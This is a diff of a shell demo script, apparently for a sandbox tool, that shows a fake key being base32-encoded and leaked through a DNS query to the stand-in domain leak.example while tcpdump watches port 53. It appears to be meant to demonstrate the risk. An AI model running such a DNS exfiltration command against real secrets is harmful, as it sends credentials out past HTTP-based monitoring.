@@ -36,8 +36,12 @@ leak='dig +short +tries=1 +time=2 $(base32 -w0 < fake.key | tr -d =).leak.exampl
 # shellcheck disable=SC2016 # awk fields, not shell variables
 watch='sudo tcpdump -nli any port 53 2>/dev/null | awk '"'"'/leak/ {print $2, $3, $(NF-1); fflush()}'"'"' &'
 
+# Ask for the sudo password now, in the foreground: a background job cannot read it.
+sudo -v
+
 say "host: watch DNS on port 53 (interface, direction, name only)"
 show "$watch"
+sleep 1 # tcpdump needs a moment before it captures
 say "bottle, step 4 (network on): encode the fake key as a host name"
 show "bottle.sh --step 4 -- sh -c '$leak'"
 say "tcpdump shows the fake secret in the query name. no HTTP request was necessary"
